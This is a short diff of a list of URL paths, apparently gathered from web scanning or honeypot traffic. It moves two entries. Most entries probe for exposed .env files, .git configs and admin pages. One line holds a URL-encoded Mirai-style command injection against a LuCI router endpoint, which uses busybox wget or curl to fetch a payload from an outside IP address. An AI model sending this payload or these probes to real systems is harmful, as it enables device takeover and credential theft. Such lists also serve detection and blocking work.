@@ -1635,6 +1635,7 @@ cbs/
 cdw-backend/.env
 centreon/api/latest/platform/versions
 cgi-bin/luci
+cgi-bin/luci/_stok=/locale
 cgi-bin/luci/_stok=/locale_form=country_operation=write_country=__echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff_
 cgi-bin/mainfunction.cgi/apmcfgupload
 cgi-bin/phpinfo.php
@@ -1773,6 +1774,7 @@ old/.env.production
 old/.env.staging
 one.one.one.one:443
 onvif/device_service
+op/1_md/1/1/1/1/9
 openai.json
 opencart/.env
 opt/.env
@@ -2112,7 +2114,6 @@ cardea/backend/.env
 cdn/.env
 cgi-bin/config.exp
 cgi-bin/luci/_stok=/local_form=country
-cgi-bin/luci/_stok=/locale
 cgi-bin/main.pl
 ch2-mytodo/.env
 ch8-mytodo/.env
@@ -2327,7 +2328,6 @@ old/.git/
 old/.git/HEAD
 old/.git/config
 old/phpinfo.php
-op/1_md/1/1/1/1/9
 openai.config
 opencode.json
 opt/app/.env
